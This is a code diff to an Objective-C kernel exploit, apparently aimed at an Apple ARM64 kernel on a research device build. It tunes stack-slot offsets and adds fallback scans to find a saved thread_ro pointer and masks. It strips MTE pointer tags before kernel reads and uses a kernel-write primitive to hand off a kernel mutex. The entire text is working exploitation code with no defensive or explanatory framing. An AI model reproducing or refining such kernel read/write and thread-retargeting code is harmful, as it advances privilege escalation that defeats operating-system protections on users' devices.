@@ -45,8 +45,12 @@ typedef NS_ENUM(uint32_t, RCDuoWorkerOp) {
 
 enum { kDuoWorkerMaxWrite = 0x200 };
 
-static const uint64_t kDuoWorkerTROStackSlot = UINT64_C(0x128);
-static const uint64_t kDuoWorkerTROMaskSlot = UINT64_C(0x138);
+/* VRESEARCH1 24A446: at the blocked helper's saved SP, the saved x27
+ * (dummy thread_ro) is at sp+0x118 and the saved x25 (masks) is at
+ * sp+0x128.  Keep adjacent-layout fallbacks so a wrong primary does not
+ * require another fresh boot. */
+static const uint64_t kDuoWorkerTROStackSlot = UINT64_C(0x118);
+static const uint64_t kDuoWorkerTROMaskSlot = UINT64_C(0x128);
 static const uint64_t kDuoWorkerVAMask = UINT64_C(0x3ffffffffff);
 static const uint64_t kDuoWorkerVASign = UINT64_C(0x20000000000);
 static const uint64_t kDuoWorkerTagMask = UINT64_C(0x0f00000000000000);
@@ -686,10 +690,13 @@ static BOOL RCIOIsKernelPointer(uint64_t value) {
 }
 
 static uint64_t RCIOPointerForAccess(uint64_t raw) {
-    if (RCIOIsKernelPointer(raw)) return raw;
+    // Kernel MTE tags occupy bits 59:56 of stored pointers. Normalize the
+    // top byte to 0xff before using the pointer as a KRW read address; the
+    // ANE read carrier dereferences it directly and faults on a tagged
+    // non-canonical address.
     uint64_t value = raw & kDuoWorkerVAMask;
     if (value & kDuoWorkerVASign) value |= ~kDuoWorkerVAMask;
-    return (value & ~kDuoWorkerTagMask) | (raw & kDuoWorkerTagMask);
+    return value;
 }
 
 static BOOL RCIOWorkerRead64(uint64_t address, uint64_t *value,
@@ -865,14 +872,18 @@ static BOOL RCIOWorkerTROScript(
     BOOL success = NO;
     BOOL readSessionOpen = NO;
     uint32_t failurePhase = 0;
-    status = krw_kread_bulk_session_begin();
-    if (status != KRWStatusOK) {
-        fprintf(stderr,
-            "RC DUO WORKER_IO script_read_session phase=stack begin=%d error=%s\n",
-            status, krw_last_error().UTF8String ?: "unknown");
-        goto release_mutex;
+    const BOOL noBulkSession =
+        (krw_info().capabilities & KRWCapabilityNoBulkReadSession) != 0;
+    if (!noBulkSession) {
+        status = krw_kread_bulk_session_begin();
+        if (status != KRWStatusOK) {
+            fprintf(stderr,
+                "RC DUO WORKER_IO script_read_session phase=stack begin=%d error=%s\n",
+                status, krw_last_error().UTF8String ?: "unknown");
+            goto release_mutex;
+        }
+        readSessionOpen = YES;
     }
-    readSessionOpen = YES;
     for (unsigned attempt = 1; attempt <= 3; ++attempt) {
         result.phase = 2;
         if (RCIOWorkerRead64(plan.helperThread +
@@ -891,30 +902,58 @@ static BOOL RCIOWorkerTROScript(
         usleep(50000);
     }
     if (!RCIOIsKernelPointer(result.kernelSP)) goto release_mutex;
-    result.troSlot = result.kernelSP + kDuoWorkerTROStackSlot;
-    maskSlot = result.kernelSP + kDuoWorkerTROMaskSlot;
     result.phase = 3;
-    if (!RCIOWorkerRead64(result.troSlot, &result.savedTro,
-                          "saved-tro") ||
-        !RCIOWorkerRead64(maskSlot, &result.savedMask,
-                          "saved-mask") ||
-        result.savedTro != plan.dummyTro ||
-        result.savedMask != plan.masks) {
-        fprintf(stderr,
-            "RC DUO WORKER_IO script_signature=FAIL tro=0x%016llx mask=0x%016llx expected_tro=0x%016llx expected_mask=0x%016llx\n",
-            result.savedTro, result.savedMask, plan.dummyTro, plan.masks);
-        goto release_mutex;
+    {
+        static const uint64_t troOffsets[] = {
+            kDuoWorkerTROStackSlot, 0x18, 0xa8, 0x120,
+        };
+        static const uint64_t maskOffsets[] = {
+            kDuoWorkerTROMaskSlot, 0x28, 0xb8, 0x138,
+        };
+        BOOL troFound = NO, maskFound = NO;
+        for (unsigned i = 0;
+             i < sizeof(troOffsets) / sizeof(troOffsets[0]); ++i) {
+            uint64_t candidate = 0;
+            if (RCIOWorkerRead64(result.kernelSP + troOffsets[i],
+                                 &candidate, "saved-tro") &&
+                candidate == plan.dummyTro) {
+                result.troSlot = result.kernelSP + troOffsets[i];
+                result.savedTro = candidate;
+                troFound = YES;
+                break;
+            }
+        }
+        for (unsigned i = 0;
+             i < sizeof(maskOffsets) / sizeof(maskOffsets[0]); ++i) {
+            uint64_t candidate = 0;
+            if (RCIOWorkerRead64(result.kernelSP + maskOffsets[i],
+                                 &candidate, "saved-mask") &&
+                candidate == plan.masks) {
+                maskSlot = result.kernelSP + maskOffsets[i];
+                result.savedMask = candidate;
+                maskFound = YES;
+                break;
+            }
+        }
+        if (!troFound || !maskFound) {
+            fprintf(stderr,
+                "RC DUO WORKER_IO script_signature=FAIL tro=0x%016llx mask=0x%016llx expected_tro=0x%016llx expected_mask=0x%016llx\n",
+                result.savedTro, result.savedMask, plan.dummyTro, plan.masks);
+            goto release_mutex;
+        }
     }
     fprintf(stderr,
-        "RC DUO WORKER_IO script_signature=PASS sp=0x%016llx slot=0x%016llx\n",
-        result.kernelSP, result.troSlot);
-    status = krw_kread_bulk_session_end();
-    readSessionOpen = NO;
-    if (status != KRWStatusOK) {
-        fprintf(stderr,
-            "RC DUO WORKER_IO script_read_session phase=stack end=%d error=%s\n",
-            status, krw_last_error().UTF8String ?: "unknown");
-        goto release_mutex;
+        "RC DUO WORKER_IO script_signature=PASS sp=0x%016llx slot=0x%016llx mask_slot=0x%016llx\n",
+        result.kernelSP, result.troSlot, maskSlot);
+    if (readSessionOpen) {
+        status = krw_kread_bulk_session_end();
+        readSessionOpen = NO;
+        if (status != KRWStatusOK) {
+            fprintf(stderr,
+                "RC DUO WORKER_IO script_read_session phase=stack end=%d error=%s\n",
+                status, krw_last_error().UTF8String ?: "unknown");
+            goto release_mutex;
+        }
     }
     result.phase = 4;
     result.flags |= RCDuoTROResultRetargetAttempted;
@@ -961,7 +1000,7 @@ release_mutex:
     if (!(result.flags & RCDuoTROResultRetargeted))
         failurePhase = result.phase;
     result.phase = 5;
-    if (!readSessionOpen) {
+    if (!readSessionOpen && !noBulkSession) {
         status = krw_kread_bulk_session_begin();
         if (status == KRWStatusOK) {
             readSessionOpen = YES;
@@ -990,13 +1029,15 @@ release_mutex:
     if (((uint32_t)mutexWord & UINT32_C(0x0fffffff)) != plan.ownerCtid ||
         ((uint32_t)mutexWord & UINT32_C(0xf0000000)) !=
             UINT32_C(0x40000000) || (mutexWord >> 32) != 0) goto complete;
-    status = krw_kread_bulk_session_end();
-    readSessionOpen = NO;
-    if (status != KRWStatusOK) {
-        fprintf(stderr,
-            "RC DUO WORKER_IO script_read_session phase=mutex end=%d error=%s\n",
-            status, krw_last_error().UTF8String ?: "unknown");
-        goto complete;
+    if (readSessionOpen) {
+        status = krw_kread_bulk_session_end();
+        readSessionOpen = NO;
+        if (status != KRWStatusOK) {
+            fprintf(stderr,
+                "RC DUO WORKER_IO script_read_session phase=mutex end=%d error=%s\n",
+                status, krw_last_error().UTF8String ?: "unknown");
+            goto complete;
+        }
     }
     result.phase = 6;
     status = krw_kwrite64_exact(
@@ -1005,14 +1046,16 @@ release_mutex:
         "RC DUO WORKER_IO script_handoff status=%d mutex=0x%016llx\n",
         status, plan.dummyMutex);
     if (status != KRWStatusOK) goto complete;
-    status = krw_kread_bulk_session_begin();
-    if (status != KRWStatusOK) {
-        fprintf(stderr,
-            "RC DUO WORKER_IO script_read_session phase=handoff begin=%d error=%s\n",
-            status, krw_last_error().UTF8String ?: "unknown");
-        goto complete;
+    if (!noBulkSession) {
+        status = krw_kread_bulk_session_begin();
+        if (status != KRWStatusOK) {
+            fprintf(stderr,
+                "RC DUO WORKER_IO script_read_session phase=handoff begin=%d error=%s\n",
+                status, krw_last_error().UTF8String ?: "unknown");
+            goto complete;
+        }
+        readSessionOpen = YES;
     }
-    readSessionOpen = YES;
     // The waiter may consume the ownerless handoff before this read. Both the
     // published ownerless word and the resulting unlocked zero are safe.
     if (!RCIOWorkerRead64(plan.dummyMutex, &result.mutexReadback,
@@ -1020,13 +1063,15 @@ release_mutex:
         (result.mutexReadback != UINT64_C(0x0000000040000000) &&
          result.mutexReadback != 0))
         goto complete;
-    status = krw_kread_bulk_session_end();
-    readSessionOpen = NO;
-    if (status != KRWStatusOK) {
-        fprintf(stderr,
-            "RC DUO WORKER_IO script_read_session phase=handoff end=%d error=%s\n",
-            status, krw_last_error().UTF8String ?: "unknown");
-        goto complete;
+    if (readSessionOpen) {
+        status = krw_kread_bulk_session_end();
+        readSessionOpen = NO;
+        if (status != KRWStatusOK) {
+            fprintf(stderr,
+                "RC DUO WORKER_IO script_read_session phase=handoff end=%d error=%s\n",
+                status, krw_last_error().UTF8String ?: "unknown");
+            goto complete;
+        }
     }
     result.flags |= RCDuoTROResultOwnerless;
     result.phase = 7;
